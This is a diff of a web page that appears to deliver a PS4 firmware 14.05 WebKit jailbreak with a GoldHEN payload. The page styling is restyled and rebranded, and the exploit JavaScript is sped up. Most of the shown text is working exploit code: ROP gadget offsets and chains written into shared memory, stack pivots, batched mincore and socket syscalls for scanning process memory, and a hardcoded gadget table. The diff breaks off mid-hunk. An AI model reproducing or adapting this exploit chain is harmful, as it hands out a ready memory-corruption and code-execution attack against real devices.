@@ -1,5 +1,5 @@
 <!doctype html>
-<html lang="pt-BR">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <!-- This site is hosted on Netlify. Anyone can build and deploy a site
@@ -9,91 +9,119 @@
 <meta http-equiv="Pragma" content="no-cache">
 <meta http-equiv="Expires" content="0">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>REIS GAMES | Painel de acompanhamento</title>
+<title>webkit 14.05</title>
 <style>
+:root{
+  color-scheme:dark;
+  --bg:#070b12;
+  --panel:#0d1420;
+  --panel2:#101b2b;
+  --line:#1c2c43;
+  --blue:#287bff;
+  --cyan:#35c7ff;
+  --text:#e8f1ff;
+  --muted:#8193aa;
+  --green:#42d392;
+  --red:#ff667a;
+}
 *{box-sizing:border-box}
-html,body{margin:0;width:100%;height:100%;background:#071226;color:#e8f3ff}
-body{font:13px/1.6 Consolas,"Courier New",monospace;display:flex;flex-direction:column;overflow:hidden;background:radial-gradient(ellipse at 85% 0%,#183f7a 0%,transparent 45%),linear-gradient(145deg,#071226,#0b1c38 75%,#061020)}
-#hdr{margin:18px 20px 0;padding:22px 26px;border:1px solid #315887;border-radius:18px 18px 0 0;background:linear-gradient(110deg,#173866,#0c2042);display:flex;align-items:center;gap:16px;flex:0 0 auto;box-shadow:0 12px 35px #0004}
-#hdr b{font-family:Arial,sans-serif;font-size:23px;font-weight:800;letter-spacing:3px;color:#eaf7ff}
-#hdr b:before{content:"REIS GAMES  /  ";color:#60c3ff}
-#hdr span{font-size:12px;letter-spacing:1px;color:#a7d6ff;border:1px solid #396698;border-radius:20px;padding:6px 10px}
-#hdr .st{margin-left:auto;font:700 12px Arial,sans-serif;letter-spacing:1px;color:#bdd9f5;border:1px solid #50709b;padding:9px 15px;border-radius:22px;background:#132e50}
-#hdr .st.ok{color:#65e7b5;border-color:#247f68}
-#hdr .st.bad{color:#ff929d;border-color:#ad465b}
-#hdr .st.run{color:#75caff;border-color:#378cc7}
-#bar{height:5px;background:#152f50;flex:0 0 5px;margin:0 20px}
-#bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#197df0,#75ddff);transition:width .3s}
-#bar.bad i{background:#fa7183}#bar.ok i{background:#4ae3b0}
-#log{flex:1 1 auto;overflow-y:auto;margin:0 20px;padding:25px 26px;white-space:pre-wrap;word-break:break-word;font-size:13px;line-height:1.85;color:#bcd5f4;background:#071426d9;border:1px solid #28476e;border-top:0;border-bottom:0}
-#log>div{padding:3px 0;border-bottom:1px solid #ffffff08}
-#log .ok{color:#78e9bd}#log .bad{color:#ff8f9c}#log .warn{color:#ffd38c}#log .dim{color:#7795b9}
-#foot{margin:0 20px 18px;padding:15px 26px;border:1px solid #28476e;border-radius:0 0 18px 18px;background:#102849;flex:0 0 auto;color:#9ac7ed;font-size:11px;letter-spacing:1px}
-#foot:after{content:"  •  Painel personalizado";color:#60b9ed}
-#b,#btn-hen,#payload-select,#btn-log{display:none!important}
+html,body{margin:0;width:100%;height:100%;min-height:100%;background:var(--bg);color:var(--text)}
+body{
+  font:13px/1.55 "Segoe UI",Arial,sans-serif;
+  display:flex;flex-direction:column;overflow:hidden;
+  background:
+    radial-gradient(ellipse at 50% -20%,rgba(40,123,255,.19),transparent 58%),
+    linear-gradient(180deg,#0a1220 0%,#070b12 48%,#05080e 100%);
+}
+#hdr{
+  min-height:70px;padding:14px 20px;
+  border-bottom:1px solid var(--line);
+  background:rgba(9,16,27,.94);
+  display:flex;align-items:center;gap:13px;flex:0 0 auto;
+  box-shadow:0 8px 28px rgba(0,0,0,.22);
+}
+#hdr b{
+  font-size:0;font-weight:800;letter-spacing:1.8px;color:#fff;
+  display:flex;align-items:center;gap:10px;
+}
+#hdr b::before{
+  content:"R";width:36px;height:36px;display:grid;place-items:center;
+  border-radius:10px;border:1px solid rgba(53,199,255,.55);
+  background:linear-gradient(145deg,rgba(40,123,255,.28),rgba(53,199,255,.08));
+  color:#fff;font-size:20px;font-weight:900;letter-spacing:-1px;
+  box-shadow:inset 0 0 18px rgba(40,123,255,.14),0 0 18px rgba(40,123,255,.12);
+}
+#hdr b::after{content:"REIS GAMES";font-size:14px;letter-spacing:2.2px;color:#f3f7ff}
+#hdr span{font-size:10px;letter-spacing:1.3px;color:#8fa6c2;text-transform:uppercase}
+#hdr .st{
+  margin-left:auto;font-size:10px;letter-spacing:1.5px;color:#a9bad0;
+  padding:6px 10px;border:1px solid #263b57;border-radius:999px;
+  background:#0b1523;min-width:76px;text-align:center;
+}
+#hdr .st::before{content:"";display:inline-block;width:6px;height:6px;border-radius:50%;margin:0 7px 1px 0;background:#8fa6c2}
+#hdr .st.ok{color:var(--green);border-color:rgba(66,211,146,.35)}
+#hdr .st.ok::before{background:var(--green);box-shadow:0 0 8px var(--green)}
+#hdr .st.bad{color:var(--red);border-color:rgba(255,102,122,.4)}
+#hdr .st.bad::before{background:var(--red)}
+#hdr .st.run{color:var(--cyan);border-color:rgba(53,199,255,.4)}
+#hdr .st.run::before{background:var(--cyan);box-shadow:0 0 8px var(--cyan)}
+#bar{height:3px;background:#142238;flex:0 0 3px}
+#bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--blue),var(--cyan));transition:width .3s}
+#bar.bad i{background:var(--red)}
+#bar.ok i{background:var(--green)}
+#log{
+  flex:1 1 auto;overflow-y:auto;min-height:0;
+  margin:18px 20px 12px;padding:18px 20px;
+  white-space:pre-wrap;word-break:break-word;
+  font:12px/1.8 Consolas,"Courier New",monospace;color:#b9c9dc;
+  background:rgba(10,18,30,.78);
+  border:1px solid #1b2b42;border-radius:12px;
+  box-shadow:inset 0 1px 0 rgba(255,255,255,.025),0 12px 30px rgba(0,0,0,.16);
+  scrollbar-color:#29496f #0b1421;scrollbar-width:thin;
+}
+#log .ok{color:var(--green)}
+#log .bad{color:var(--red)}
+#log .warn{color:#ffd27a}
+#log .dim{color:#7188a5}
+#b{
+  display:block;width:calc(100% - 40px);margin:0 20px 14px;padding:17px 14px;
+  background:linear-gradient(100deg,#145bd1,#187fdb 58%,#159acb);
+  color:#fff;border:1px solid rgba(103,190,255,.55);border-radius:10px;
+  font:800 13px/1 "Segoe UI",Arial,sans-serif;letter-spacing:3px;
+  cursor:pointer;box-shadow:0 7px 22px rgba(20,104,220,.22),inset 0 1px 0 rgba(255,255,255,.16);
+}
+#b:active{background:#0d4ba8;transform:translateY(1px);box-shadow:0 2px 10px rgba(20,104,220,.2)}
+#b.off,#b:disabled{opacity:.35;cursor:default;transform:none}
+#foot{
+  padding:11px 20px;border-top:1px solid var(--line);
+  background:#080e18;flex:0 0 auto;color:#7186a1;
+  font-size:10px;letter-spacing:1.1px;text-align:center;
+}
+#btn-hen,#payload-select,#btn-log{display:none!important}
 #msg,#out{display:none!important}
-@media(max-width:600px){#hdr{margin:8px 8px 0;padding:15px;gap:8px;flex-wrap:wrap}#hdr b{font-size:17px}#hdr span{font-size:10px}#bar{margin:0 8px}#log{margin:0 8px;padding:16px;font-size:11px}#foot{margin:0 8px 8px;padding:12px}}
-
-/* REIS PS4 visual dashboard */
-body{font-family:Arial,Helvetica,sans-serif}
-#hdr{margin:24px auto 0;width:calc(100% - 40px);max-width:1050px;border-radius:22px 22px 0 0;padding:26px 30px}
-#hdr b{font-size:clamp(20px,3vw,30px)}
-#bar{margin:0 auto;width:calc(100% - 40px);max-width:1050px;height:8px;flex-basis:8px}
-#log{width:calc(100% - 40px);max-width:1050px;margin:0 auto;font:12px/1.7 Consolas,monospace;opacity:.88}
-#foot{width:calc(100% - 40px);max-width:1050px;margin:0 auto 24px}
-#visual-panel{max-width:1050px;width:calc(100% - 40px);margin:0 auto;padding:28px 30px;background:linear-gradient(135deg,#153966,#0a1d39);border-left:1px solid #315887;border-right:1px solid #315887}
-#visual-panel .eyebrow{color:#78ceff;font:700 11px Arial;letter-spacing:3px}
-#visual-panel h1{margin:8px 0 10px;font:800 clamp(28px,4vw,46px) Arial;color:#fff}
-#visual-panel h1 em{font-style:normal;color:#6cc8ff}
-#visual-panel p{font:14px/1.5 Arial;color:#bbd3f0;margin:0 0 20px}
-#visual-panel .summary{display:flex;align-items:center;justify-content:space-between;gap:15px;flex-wrap:wrap}
-#visual-panel .badge{border-radius:25px;padding:10px 15px;background:#123452;border:1px solid #46749f;color:#bde8ff;font:700 12px Arial}
-#visual-panel .track{height:14px;border-radius:30px;background:#07172c;border:1px solid #396087;overflow:hidden;margin:20px 0 8px}
-#visual-panel .track>i{display:block;height:100%;width:0;background:linear-gradient(90deg,#197df0,#70e0ff);transition:width .3s}
-#visual-panel .progress-label{display:flex;justify-content:space-between;color:#c4def7;font:13px Arial}
-#visual-panel .hint{margin-top:18px;font:12px Arial;color:#91b5d9}
-#log{display:none}
-body.show-log #log{display:block;min-height:150px}
-#toggle-log{cursor:pointer;border:1px solid #4c79a8;background:#153d68;color:#eaf7ff;border-radius:10px;padding:11px 16px;font:700 13px Arial}
-#toggle-log:focus-visible{outline:3px solid #8bdcff}
-@media(max-width:600px){#hdr,#bar,#log,#visual-panel,#foot{width:calc(100% - 16px)}#visual-panel{padding:22px 16px}#hdr{margin-top:8px;padding:16px}#foot{margin-bottom:8px}}
-
-  /* REIS GAMES: camada visual e acessibilidade, sem alterar a logica de execucao */
-  :root{color-scheme:dark;--focus:#9ee8ff;--surface:#10294b;--border:#517ca7}
-  body{min-height:100vh;min-height:100dvh;overflow-y:auto;overflow-x:hidden;line-height:1.55}
-  #hdr{box-shadow:0 16px 42px rgba(0,0,0,.32);gap:14px}
-  #hdr b{letter-spacing:.07em;line-height:1.2}
-  #hdr .st{white-space:nowrap}
-  #visual-panel{position:relative;background:linear-gradient(135deg,#174477,#102b52 58%,#0c2445);padding:clamp(20px,4vw,42px);border-color:var(--border)}
-  #visual-panel h1{line-height:1.13;letter-spacing:-.025em;max-width:22ch}
-  #visual-panel p{max-width:65ch;color:#d4e7fa}
-  #visual-panel .badge{color:#e0f3ff;border-color:#6496c4}
-  #visual-panel .track{height:16px;border-color:#638bb5}
-  #visual-panel .progress-label{gap:14px;flex-wrap:wrap}
-  #visual-panel .hint{color:#c2d9ef}
-  #toggle-log{min-height:44px;min-width:44px;background:#1d5184;border-color:#80b6e3;color:#fff;transition:background .15s ease}
-  #toggle-log:hover{background:#28669e}
-  #toggle-log:focus-visible,#log:focus-visible{outline:3px solid var(--focus);outline-offset:4px}
-  #log{max-height:45vh;overflow:auto;overscroll-behavior:contain;color:#d4e6fa}
-  #log>div{overflow-wrap:anywhere}
-  #foot{color:#c3dbf1}
-  @media(max-width:600px){#hdr{align-items:flex-start}#hdr .st{margin-left:0}#visual-panel .summary{align-items:stretch}#toggle-log{width:100%}#visual-panel .progress-label{font-size:12px}}
-  @media(prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;scroll-behavior:auto!important;transition:none!important}}
-  @media(forced-colors:active){#visual-panel .track>i,#bar i{background:Highlight}#toggle-log{border:2px solid ButtonText}}
+@media(max-width:520px){
+  #hdr{min-height:62px;padding:12px 14px;gap:9px}
+  #hdr b::before{width:32px;height:32px}
+  #hdr b::after{font-size:12px;letter-spacing:1.5px}
+  #hdr span{font-size:9px}
+  #hdr .st{min-width:65px;padding:5px 7px;font-size:9px}
+  #log{margin:12px 12px 10px;padding:14px 13px;font-size:11px}
+  #b{width:calc(100% - 24px);margin:0 12px 10px;padding:16px}
+  #foot{padding:10px 12px;font-size:9px}
+}
 </style>
 </head>
 <body>
-<header id="hdr" role="banner">
-  <b>GOLD.HEN</b>
+<div id="hdr">
+  <b>OUTPUT</b>
   <span id="hdr-fw">PS4 14.05</span>
-  <div id="hdr-st" class="st" role="status" aria-live="polite" aria-atomic="true">PRONTO</div>
-</header>
-<div id="bar" aria-hidden="true"><i id="fill"></i></div>
-<section id="visual-panel" aria-label="Acompanhamento de execução"><div class="eyebrow">REIS GAMES • PAINEL DE ACOMPANHAMENTO</div><h1>Preparando <em>seu sistema</em></h1><p>Acompanhe o andamento pela barra abaixo. O resultado depende da execução real e pode apresentar erros.</p><div class="summary"><span class="badge" id="visual-state" role="status" aria-live="polite">Pronto para iniciar</span><button id="toggle-log" type="button" aria-controls="log" aria-expanded="false">Visualizar detalhes técnicos</button></div><div class="track" aria-hidden="true"><i id="visual-fill"></i></div><div class="progress-label"><span id="visual-message">Aguardando informações</span><strong id="visual-percent">0%</strong></div><div class="hint">A barra acompanha as etapas informadas pelo programa. Não é uma previsão de tempo nem garantia de sucesso.</div></section>
-<div id="log" role="log" aria-label="Detalhes técnicos" aria-live="off" tabindex="0"></div>
-<div id="foot">© ReisHub</div>
+  <div id="hdr-st" class="st">READY</div>
+</div>
+<div id="bar"><i id="fill"></i></div>
+<div id="log"></div>
+<button id="b" type="button">START</button>
+<div id="foot">© mansoor0x · fix by xiBryan</div>
 <!-- Hidden compatibility controls: retained for the original script. -->
-<button id="b" type="button" aria-hidden="true" tabindex="-1">ROOT</button>
 <select id="payload-select" disabled><option value="goldhen" selected>GoldHEN</option></select>
 <button id="btn-hen" type="button" disabled>GOLDHEN</button>
 <a id="btn-log" href="results.log">LOG</a>
@@ -503,57 +531,120 @@ function run(){
               if(rx>0n && tx>0n && brv===0n && crv===0n && wrv===8n){ scanTxFd=tx; scanRxFd=rx; doSys(3,rx,scanDrain,16n,0n,0n,22); RW.read64(SCR); return true; }
               return false;
             }
-            function findMarkerD398(ma, sentLo, sentHi){
+            var __fastT0=(typeof performance!=="undefined"&&performance.now)?performance.now():Date.now();
+            var __ms=function(){ var nw=(typeof performance!=="undefined"&&performance.now)?performance.now():Date.now(); return Math.round(nw-__fastT0); };
+            var GD_POP_RDI=bse+0xf7adn, GD_POP_RSI=bse+0xbe855n, GD_POP_RDX=bse+0x181b00n, GD_POP_RCX=bse+0x13e4bn, GD_POP_R8=bse+0x1761991n, GD_POP_R9=bse+34910406n, GD_POP_RAX=bse+0x2ec83n, GD_JMP_RAX=bse+0x82n, GD_MRSP_RDI=bse+0x2b1b02en, GD_MOV_RDX_RAX=bse+0x4826c9n;
+            var enumMappedFast=function(endAddr, tag){
+              var t0=__ms();
+              var BASE=0x200000000n, END=endAddr, PAGE=0x4000n;
               var VEC=baseAddr+0x3000n;
-              var base=0x200000000n, end=0x203000000n;
-              var PAGE=0x4000n;
-              var mapped=null;
-              if(!mapped){
-                mapped=[];
-                var probes=0, rvbad=0;
-                for(var pg=0x200000000n; pg<0x207000000n; pg+=0x4000n){
-                  RW.write64(VEC,0); RW.write64(VEC+8n,0);
-                  doSys(78,pg,0x4000n,VEC,0n,0n,22);
-                  if(RW.read64(SCR)===0n){
-                    if(RW.read8(VEC)&1) mapped.push(pg);
-                  } else rvbad++;
-                  probes++;
-                  if((probes%512)===0) plog("X1408S-MCP","i="+probes+" pg=0x"+pg.toString(16)+" m="+mapped.length+" bad="+rvbad);
+              var vecOff=Number(VEC-BASE);
+              var scratchAddr=baseAddr+0x7000n;
+              var scratchOff=Number(scratchAddr-BASE);
+              RW.setWindow(BASE);
+              var HB8=new Uint8Array(srcView.buffer, 0, 0x12000000);
+              var HBV=new DataView(srcView.buffer);
+              var mincoreStub=mp+BigInt(SYSOFF[78]);
+              var total=Number((END-BASE)/PAGE);
+              var N=48;
+              var mapped=[]; var probes=0;
+              var qOff=0;
+              function W(v){ HBV.setBigUint64(qOff, BigInt(v), true); qOff+=8; }
+              for(var start=0; start<total; start+=N){
+                var cnt=Math.min(N,total-start);
+                for(var zi=0; zi<cnt; zi++) HB8[vecOff+zi]=0;
+                qOff=scratchOff;
+                for(var j=0;j<cnt;j++){
+                  W(GD_POP_RDI); W(BASE+BigInt((start+j)*0x4000));
+                  W(GD_POP_RSI); W(0x4000n);
+                  W(GD_POP_RDX); W(VEC+BigInt(j));
+                  W(GD_POP_RAX); W(mincoreStub);
+                  W(GD_JMP_RAX);
                 }
-                cachedMapped=mapped;
-                plog("X1408S-MC-ENUM","probes="+probes+" mapped="+mapped.length+" rvbad="+rvbad);
+                W(GD_POP_RDX); W(SCR); W(GD_MOV_RDX_RAX); W(GD_POP_RCX);
+                for(var ti=0; ti<tailC.length; ti++) W(tailC[ti]);
+                dv.setBigUint64(0x280, GD_POP_RDI, true);
+                dv.setBigUint64(0x288, scratchAddr, true);
+                dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                trig(22);
+                for(var j2=0; j2<cnt; j2++){ if(HB8[vecOff+j2]!==0) mapped.push(BASE+BigInt((start+j2)*0x4000)); }
+                probes+=cnt;
+                if((probes%4096)===0 || probes===total) plog("X1408S-MCP","i="+probes+" m="+mapped.length+" ms="+(__ms()-t0));
               }
+              plog("X1408S-MC-ENUM","probes="+probes+" mapped="+mapped.length+" ms="+(__ms()-t0));
+              return mapped;
+            };
+            function findMarkerD398(ma, sentLo, sentHi){
+              var t0=__ms();
+              var mapped=enumMappedFast(0x207000000n,"X1408S-MC-ENUM");
+              cachedMapped=mapped;
               RW.setWindow(0x200000000n);
+              var BASE=0x200000000n;
               var sLo=sentLo>>>0, sHi=sentHi>>>0;
               var foundD=0n, foundAt=0n, hits=0;
               var haveSock=ensureScanSock();
-              var skipLow=0, skipPg=0;
-              for(var mi=0;mi<mapped.length && !foundD;mi++){
-                var pgA=mapped[mi];
-                if(pgA<0x200400000n){ skipLow++; continue; }
-                if(haveSock){
-                  doSys(4,scanTxFd,pgA+0x220n,8n,0n,0n,22);
-                  if(RW.read64(SCR)!==8n){ skipPg++; continue; }
-                  doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
-                }
-                var winOff=Number(pgA-0x200000000n);
-                var u32=new Uint32Array(srcView.buffer,winOff,0x1000);
+              var skipLow=0;
+              var pages=[];
+              for(var mi=0; mi<mapped.length; mi++){ if(mapped[mi]<0x200400000n){ skipLow++; continue; } pages.push(mapped[mi]); }
+              var HBV=new DataView(srcView.buffer);
+              var RES=baseAddr+0x6400n; var resOff=Number(RES-BASE);
+              var scratchAddr=baseAddr+0x7000n; var scratchOff=Number(scratchAddr-BASE);
+              var writeStub=mp+BigInt(SYSOFF[4]), recvStub=mp+BigInt(SYSOFF[29]);
+              var qOff=0; function W(v){ HBV.setBigUint64(qOff, BigInt(v), true); qOff+=8; }
+              var scanned=0;
+              var scanOne=function(pgA){
+                var winOff=Number(pgA-BASE);
+                var u32=new Uint32Array(srcView.buffer, winOff, 0x1000);
                 var foundOff=-1;
                 if(u32[0x88]===sLo && u32[0x89]===sHi) foundOff=0x220;
                 else {
-                  for(var so=0; so<0x4000; so+=4){
-                    var ui=so>>>2;
-                    if(u32[ui]===sLo && u32[ui+1]===sHi){ foundOff=so; break; }
+                  var idx=u32.indexOf(sLo);
+                  while(idx>=0 && idx<=0xFFE){
+                    if(u32[idx+1]===sHi){ foundOff=idx*4; break; }
+                    idx=u32.indexOf(sLo, idx+1);
                   }
                 }
-                if(foundOff>=0){ hits++; foundD=pgA+BigInt(foundOff); foundAt=pgA; break; }
-                if((mi%256)===0) plog("X1408S-SCANP","mi="+mi+" pg=0x"+pgA.toString(16)+" hits="+hits+" skip="+skipPg);
+                if(foundOff>=0){ hits++; foundD=pgA+BigInt(foundOff); foundAt=pgA; return true; }
+                return false;
+              };
+              if(haveSock){
+                var N=16;
+                var okN=0;
+                for(var pi=0; pi<pages.length && !foundD; pi+=N){
+                  var cnt=Math.min(N, pages.length-pi);
+                  qOff=scratchOff;
+                  for(var j=0;j<cnt;j++){
+                    var pg=pages[pi+j];
+                    W(GD_POP_RDI); W(scanTxFd); W(GD_POP_RSI); W(pg+0x220n); W(GD_POP_RDX); W(8n); W(GD_POP_RAX); W(writeStub); W(GD_JMP_RAX);
+                    W(GD_POP_RDX); W(RES+BigInt(j)*8n); W(GD_MOV_RDX_RAX);
+                    W(GD_POP_RDI); W(scanRxFd); W(GD_POP_RSI); W(scanDrain); W(GD_POP_RDX); W(16n); W(GD_POP_RCX); W(0x80n); W(GD_POP_R8); W(0n); W(GD_POP_R9); W(0n); W(GD_POP_RAX); W(recvStub); W(GD_JMP_RAX);
+                  }
+                  W(GD_POP_RDX); W(SCR); W(GD_MOV_RDX_RAX); W(GD_POP_RCX);
+                  for(var ti=0; ti<tailC.length; ti++) W(tailC[ti]);
+                  dv.setBigUint64(0x280, GD_POP_RDI, true);
+                  dv.setBigUint64(0x288, scratchAddr, true);
+                  dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                  trig(22);
+                  for(var j2=0; j2<cnt && !foundD; j2++){
+                    if(HBV.getBigUint64(resOff+j2*8, true)===8n){ okN++; scanOne(pages[pi+j2]); } else scanned++;
+                  }
+                  if((pi%256)===0) plog("X1408S-SCANP","mi="+pi+" hits="+hits+" skip="+scanned+" ms="+(__ms()-t0));
+                }
+                plog("X1408S-MCSTATS","pages="+pages.length+" ok="+okN+" sock=true ms="+(__ms()-t0));
+              } else {
+                for(var ri=0; ri<pages.length && !foundD; ri++){
+                  if(scanOne(pages[ri])===false){
+                    scanned++;
+                    if((ri%256)===0) plog("X1408S-SCANP","mi="+ri+" pg=0x"+pages[ri].toString(16)+" hits="+hits+" skip=0");
+                  }
+                }
               }
-              if(skipLow||skipPg) plog("X1408S-SKIP","skipLow="+skipLow+" skipPg="+skipPg+" sock="+haveSock);
+              if(skipLow||scanned) plog("X1408S-SKIP","skipLow="+skipLow+" skipPg="+scanned+" sock="+haveSock);
               if(foundD) plog("X1408S-SCAN","sent=0x"+sLo.toString(16)+" hit d=0x"+foundD.toString(16)+" page=0x"+foundAt.toString(16)+" hits="+hits);
               else plog("X1408S-SCAN","sent=0x"+sLo.toString(16)+" nohit hits="+hits);
               return {o:0n,d:foundD};
             }
+
             async function workerProbe398(){
               var worker398=null, rpc398=null, markerArr=null, D=0n;
               try{
@@ -630,6 +721,19 @@ function run(){
                   var p2=(pat[0]|(pat[1]<<8))&0xffff;
                   return mU16.indexOf(p2)*2;
                 };
+                var KNOWN=null;
+                if(mU8[1319728]===0x5f && mU8[1319729]===0xc3 && mU8[842232]===0x5e && mU8[842233]===0xc3 && mU8[1579776]===0x5a && mU8[1579777]===0xc3 && mU8[12439572]===0x48 && mU8[12439573]===0x8b && mU8[12439574]===0x50 && mU8[44990922]===0x52 && mU8[44990923]===0x5c && mU8[44990924]===0xc3 && mU8[24404]===0x31 && mU8[24405]===0xc0 && mU8[24406]===0xc3 && mU8[1028946]===0xc9 && mU8[1028947]===0xc3 && mU8[365042]===0x58 && mU8[365043]===0xc3 && mU8[885122]===0x59 && mU8[885123]===0xc3){ KNOWN={RDI:1319728,RSI:842232,RDX:1579776,RCX:885122,RAX:365042,R8:-1,R9:-1,LV:1028946,MR:15811692,G0:43557704,G1:1107907,G2:2570016,G3:18758204,G4:-1,G5:44990922,G4B:12439572,XOR:24404,R9a:-1,R9b:34910406,R9c:-1}; }
+                var offRDI,offRSI,offRDX,offRCX,offRAX,offR8,offR9,offLV,offMR,offG0,offG1=-1,offG2,offG3,offG4=-1,offG5,offXOR,offR9a=-1,offR9b=-1,offR9c=-1,offG4B=-1,pivSp=0;
+                if(KNOWN){
+                  offRDI=KNOWN.RDI; offRSI=KNOWN.RSI; offRDX=KNOWN.RDX; offRCX=KNOWN.RCX; offRAX=KNOWN.RAX; offR8=KNOWN.R8; offR9=KNOWN.R9;
+                  offLV=KNOWN.LV; offMR=KNOWN.MR; offG0=KNOWN.G0; offG1=KNOWN.G1; offG2=KNOWN.G2; offG3=KNOWN.G3; offG4=KNOWN.G4;
+                  offG5=KNOWN.G5; offXOR=KNOWN.XOR; offR9a=KNOWN.R9a; offR9b=KNOWN.R9b; offR9c=KNOWN.R9c; offG4B=KNOWN.G4B;
+                  plog("X1408S-R9","a="+offR9a+" b="+offR9b+" c="+offR9c+" (known)");
+                  plog("X1408S-G5A","xor="+offXOR+" (known)");
+                  plog("X1408S-SCAN4","known RDI="+offRDI+" RSI="+offRSI+" RDX="+offRDX+" RCX="+offRCX+" RAX="+offRAX+" R8="+offR8+" R9="+offR9+" LV="+offLV+" MR="+offMR);
+                  plog("X1408S-SCAN4B","G0="+offG0+" G1="+offG1+" G2="+offG2+" G3="+offG3+" G4="+offG4+" sp=0x"+pivSp.toString(16)+" G5="+offG5);
+                  plog("X1408S-SCAN4C","G4B="+offG4B+" (known)");
+                } else {
                 var offRDI=find2([0x5f,0xc3]), offRSI=find2([0x5e,0xc3]), offRDX=find2([0x5a,0xc3]);
                 var offRCX=find2([0x59,0xc3]), offRAX=find2([0x58,0xc3]), offLV=find2([0xc9,0xc3]);
                 var offR8=find3([0x41,0x58,0xc3]), offR9=find3([0x41,0x59,0xc3]), offG5=find3([0x52,0x5c,0xc3]);
@@ -668,6 +772,7 @@ function run(){
                   ib=mU32.indexOf(p4b,ib+1);
                 }
                 plog("X1408S-SCAN4C","G4B="+offG4B);
+                }
                 var allOk=offRDI>=0&&offRSI>=0&&offRDX>=0&&offLV>=0&&offMR>=0&&offG0>=0&&offG1>=0&&offG2>=0&&offG3>=0&&offG4B>=0&&offG5>=0&&offXOR>=0;
                 if(allOk){
                   var G={};
@@ -766,39 +871,55 @@ function run(){
                     return rig;
                   };
                   var scanMarkersAll=async function(list){
-                    var VEC=baseAddr+0x3000n;
-                    var start=0x200000000n, end=0x212000000n, PAGE=0x4000n;
-                    var mapped=[];
-                    var probes=0, rvbad=0;
-                    for(var pg=start; pg<end; pg+=PAGE){
-                      RW.write64(VEC,0); RW.write64(VEC+8n,0);
-                      doSys(78,pg,PAGE,VEC,0n,0n,22);
-                      if(RW.read64(SCR)===0n){ if(RW.read8(VEC)&1) mapped.push(pg); } else rvbad++;
-                      probes++;
-                      if((probes%4096)===0) plog("X1408S-MCENUM","i="+probes+" m="+mapped.length);
-                    }
-                    plog("X1408S-MC-ENUM","probes="+probes+" mapped="+mapped.length+" rvbad="+rvbad);
+                    var t0=__ms();
+                    var mapped=enumMappedFast(0x212000000n,"X1408S-MC-ENUM");
                     RW.setWindow(0x200000000n);
+                    var BASE=0x200000000n;
+                    var pages=[];
+                    for(var mi=0; mi<mapped.length; mi++){ if(mapped[mi]>=0x200400000n) pages.push(mapped[mi]); }
                     var haveSock=ensureScanSock();
                     var want={};
                     for(var i=0;i<list.length;i++){ want[(list[i].lo>>>0)+":"+(list[i].hi>>>0)]=i; }
                     var res=new Array(list.length).fill(0n);
                     var found=0;
-                    for(var mi=0; mi<mapped.length && found<list.length; mi++){
-                      var pgA=mapped[mi];
-                      if(pgA<0x200400000n) continue;
-                      if(haveSock){
-                        doSys(4,scanTxFd,pgA+0x220n,8n,0n,0n,22);
-                        if(RW.read64(SCR)!==8n) continue;
-                        doSys(3,scanRxFd,scanDrain,16n,0n,0n,22); RW.read64(SCR);
-                      }
-                      var off=Number(pgA-0x200000000n)+0x220;
+                    var take=function(pgA){
+                      var off=Number(pgA-BASE)+0x220;
                       var u32=new Uint32Array(srcView.buffer,off,2);
                       var key=(u32[0]>>>0)+":"+(u32[1]>>>0);
                       var wi=want[key];
                       if(wi!==undefined && res[wi]===0n){ res[wi]=pgA+0x220n; found++; }
+                    };
+                    if(haveSock){
+                      var HBV=new DataView(srcView.buffer);
+                      var RES=baseAddr+0x6400n; var resOff=Number(RES-BASE);
+                      var scratchAddr=baseAddr+0x7000n; var scratchOff=Number(scratchAddr-BASE);
+                      var writeStub=mp+BigInt(SYSOFF[4]), recvStub=mp+BigInt(SYSOFF[29]);
+                      var qOff=0; function W(v){ HBV.setBigUint64(qOff, BigInt(v), true); qOff+=8; }
+                      var N=16;
+                      for(var pi=0; pi<pages.length && found<list.length; pi+=N){
+                        var cnt=Math.min(N, pages.length-pi);
+                        qOff=scratchOff;
+                        for(var j=0;j<cnt;j++){
+                          var pg=pages[pi+j];
+                          W(GD_POP_RDI); W(scanTxFd); W(GD_POP_RSI); W(pg+0x220n); W(GD_POP_RDX); W(8n); W(GD_POP_RAX); W(writeStub); W(GD_JMP_RAX);
+                          W(GD_POP_RDX); W(RES+BigInt(j)*8n); W(GD_MOV_RDX_RAX);
+                          W(GD_POP_RDI); W(scanRxFd); W(GD_POP_RSI); W(scanDrain); W(GD_POP_RDX); W(16n); W(GD_POP_RCX); W(0x80n); W(GD_POP_R8); W(0n); W(GD_POP_R9); W(0n); W(GD_POP_RAX); W(recvStub); W(GD_JMP_RAX);
+                        }
+                        W(GD_POP_RDX); W(SCR); W(GD_MOV_RDX_RAX); W(GD_POP_RCX);
+                        for(var ti=0; ti<tailC.length; ti++) W(tailC[ti]);
+                        dv.setBigUint64(0x280, GD_POP_RDI, true);
+                        dv.setBigUint64(0x288, scratchAddr, true);
+                        dv.setBigUint64(0x290, GD_MRSP_RDI, true);
+                        trig(22);
+                        for(var j2=0; j2<cnt && found<list.length; j2++){
+                          if(HBV.getBigUint64(resOff+j2*8, true)===8n) take(pages[pi+j2]);
+                        }
+                        if((pi%256)===0) plog("X1408S-SCANP","mi="+pi+" found="+found+" ms="+(__ms()-t0));
+                      }
+                    } else {
+                      for(var ri=0; ri<pages.length && found<list.length; ri++) take(pages[ri]);
                     }
-                    plog("X1408S-MC-FOUND","found="+found+"/"+list.length);
+                    plog("X1408S-MC-FOUND","found="+found+"/"+list.length+" ms="+(__ms()-t0));
                     return res;
                   };
                   var PARK_N=36;
@@ -1022,8 +1143,11 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
-                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
